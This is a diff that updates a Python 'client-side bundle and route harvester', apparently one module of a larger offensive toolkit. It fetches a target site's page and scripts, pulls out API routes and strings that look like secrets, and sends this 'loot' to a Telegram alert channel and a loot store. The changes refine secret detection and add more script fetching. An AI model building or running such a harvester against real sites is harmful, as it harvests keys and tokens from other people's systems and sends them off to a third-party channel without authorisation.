@@ -1,10 +1,11 @@
 #!/usr/bin/env python3
 """
-DOM_SINK_INSPECTOR.PY v1.0 — Client-Side Bundle & Route Harvester
+DOM_SINK_INSPECTOR.PY v1.1 — Client-Side Bundle & Route Harvester
 """
 import asyncio
 import concurrent.futures
 import hashlib
+import inspect
 import re
 import sys
 from typing import Any
@@ -17,7 +18,22 @@ from modules.telegram_notifier import send_telegram_alert
 from modules.telemetry import stream_proof
 
 ENDPOINT_PATTERN = re.compile(r"""["'](/api/[a-zA-Z0-9_\-/]+|/v\d+/[a-zA-Z0-9_\-/]+)["']""", re.I)
-SECRET_PATTERN = re.compile(r"""["']([a-zA-Z0-9_\-]{20,45})["']""", re.I)
+SECRET_PATTERN = re.compile(r"""["']([a-zA-Z0-9_\-]{20,64})["']""", re.I)
+SCRIPT_SRC_PATTERN = re.compile(r"""<script[^>]+src=["']([^"']+)["']""", re.I)
+
+_ERROR_SHELL_MARKERS = (
+    "fatal error:",
+    "uncaught runtimeexception",
+    "stack trace:",
+    "illuminate\\support\\facades",
+    "traceback (most recent call last)",
+)
+
+
+async def _maybe_await(value: Any) -> Any:
+    if inspect.isawaitable(value):
+        return await value
+    return value
 
 
 async def broadcast_tg_alert_async(loot_type, details):
@@ -32,7 +48,8 @@ def broadcast_tg_alert_sync(loot_type, details):
     try:
         loop = asyncio.get_running_loop()
         if loop.is_running():
-            loop.create_task(broadcast_tg_alert_async(loot_type, details))
+            task = loop.create_task(broadcast_tg_alert_async(loot_type, details))
+            task.add_done_callback(lambda t: t.exception() if not t.cancelled() else None)
         else:
             asyncio.run(broadcast_tg_alert_async(loot_type, details))
     except RuntimeError:
@@ -42,17 +59,63 @@ def broadcast_tg_alert_sync(loot_type, details):
             pass
 
 
-def _fetch_if_url(target_or_content: str, timeout: int = 5) -> tuple[str, str]:
+def _looks_like_secret(candidate: str) -> bool:
+    low = candidate.lower()
+    if len(candidate) < 20 or low.startswith(("http", "sha", "data", "webpack", "chunk", "assets")):
+        return False
+    if re.fullmatch(r"[0-9a-f]{32,64}", low):
+        return False
+    has_alpha = any(ch.isalpha() for ch in candidate)
+    has_digit = any(ch.isdigit() for ch in candidate)
+    return has_alpha and has_digit
+
+
+def _http_fetch_text(url: str, timeout: int = 6, max_bytes: int = 300_000) -> str:
+    req = urllib.request.Request(
+        url,
+        headers={
+            "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/124.0.0.0 Safari/537.36",
+            "Accept": "*/*",
+        },
+    )
+    with urllib.request.urlopen(req, timeout=timeout) as resp:
+        return resp.read(max_bytes).decode("utf-8", errors="ignore")
+
+
+def _fetch_if_url(target_or_content: str, timeout: int = 6, max_scripts: int = 4) -> tuple[str, str, list[str]]:
     text = (target_or_content or "").strip()
     if not text.startswith(("http://", "https://")):
-        return text, "bundle.js"
+        return text, "bundle.js", []
+
+    fetched_sources: list[str] = []
+    combined_chunks: list[str] = []
+
     try:
-        req = urllib.request.Request(text, headers={"User-Agent": "Mozilla/5.0"})
-        with urllib.request.urlopen(req, timeout=timeout) as resp:
-            raw = resp.read(250_000).decode("utf-8", errors="ignore")
-            return raw, urljoin(text, "/")
+        root_html = _http_fetch_text(text, timeout=timeout, max_bytes=200_000)
+        if root_html:
+            fetched_sources.append(text)
+            combined_chunks.append(root_html)
+
+        script_urls: list[str] = []
+        for src in SCRIPT_SRC_PATTERN.findall(root_html):
+            full_src = urljoin(text, src.strip())
+            if full_src not in script_urls:
+                script_urls.append(full_src)
+            if len(script_urls) >= max_scripts:
+                break
+
+        for s_url in script_urls:
+            try:
+                js_text = _http_fetch_text(s_url, timeout=timeout, max_bytes=250_000)
+                if js_text:
+                    fetched_sources.append(s_url)
+                    combined_chunks.append(js_text)
+            except Exception:
+                continue
+
+        return "\n".join(combined_chunks), urljoin(text, "/"), fetched_sources
     except Exception:
-        return "", text
+        return "", text, fetched_sources
 
 
 def inspect_js_bundle(bundle_content, target_context="https://example.com", source_label="bundle.js"):
@@ -64,13 +127,19 @@ def inspect_js_bundle(bundle_content, target_context="https://example.com", sour
     if not bundle_content or not isinstance(bundle_content, str):
         return [], []
 
+    lower_content = bundle_content.lower()
+    if any(m in lower_content for m in _ERROR_SHELL_MARKERS) and "<script" not in lower_content:
+        return [], []
+
     for match in ENDPOINT_PATTERN.findall(bundle_content):
-        if len(match) > 3 and not match.endswith((".js", ".css", ".png", ".jpg", ".svg")):
+        if len(match) > 3 and not match.endswith((".js", ".css", ".png", ".jpg", ".svg", ".map")):
             discovered_routes.add(match)
 
     for match in SECRET_PATTERN.findall(bundle_content):
-        if len(match) > 20 and not match.startswith(("http", "sha", "data")):
+        if _looks_like_secret(match):
             potential_secrets.add(match)
+            if len(potential_secrets) >= 25:
+                break
 
     routes_list = sorted(discovered_routes)
     secrets_list = sorted(potential_secrets)
@@ -84,16 +153,32 @@ def inspect_js_bundle(bundle_content, target_context="https://example.com", sour
             "potential_secrets": secrets_list,
         }
         broadcast_tg_alert_sync("DOM Bundle Inspection Artifacts Harvested", bundle_evidence)
-        stream_proof("DOM_BUNDLE_HARVEST", source_label, {"hash": loot_hash}, bundle_content[:300], bundle_evidence)
-        save_session_loot(
-            target=target_context,
-            endpoint=source_label,
-            finding_type="DOM_BUNDLE_INSPECTION_ARTEFACTS",
-            status=200,
-            headers={},
-            body=bundle_content,
-            extra_loot=bundle_evidence,
-        )
+        try:
+            res = stream_proof(
+                "DOM_BUNDLE_HARVEST",
+                source_label,
+                {"hash": loot_hash},
+                bundle_content[:300],
+                bundle_evidence,
+            )
+            if inspect.isawaitable(res):
+                _run_coro_sync(res)
+        except Exception:
+            pass
+        try:
+            loot_res = save_session_loot(
+                target=target_context,
+                endpoint=source_label,
+                finding_type="DOM_BUNDLE_INSPECTION_ARTEFACTS",
+                status=200,
+                headers={},
+                body=bundle_content[:16_000],
+                extra_loot=bundle_evidence,
+            )
+            if inspect.isawaitable(loot_res):
+                _run_coro_sync(loot_res)
+        except Exception:
+            pass
 
     return routes_list, secrets_list
 
@@ -104,13 +189,18 @@ async def inspect_dom_sinks(target_or_content=None, details=None, source_label="
         await broadcast_tg_alert_async(target_or_content, details)
         return {"status": "notified", "routes": [], "secrets": []}
 
-    content, resolved_source = _fetch_if_url(str(target_or_content or ""))
+    content, resolved_source, fetched_sources = await asyncio.to_thread(
+        _fetch_if_url, str(target_or_content or "")
+    )
     label = kwargs.get("endpoint") or source_label or resolved_source
     target_ctx = str(target_or_content or "https://example.com")
     routes, secrets = await asyncio.to_thread(inspect_js_bundle, content, target_ctx, label)
     return {
         "status": "completed",
         "target": target_ctx,
+        "fetched_sources": fetched_sources,
+        "routes_count": len(routes),
+        "secrets_count": len(secrets),
         "routes": routes,
         "secrets": secrets,
     }
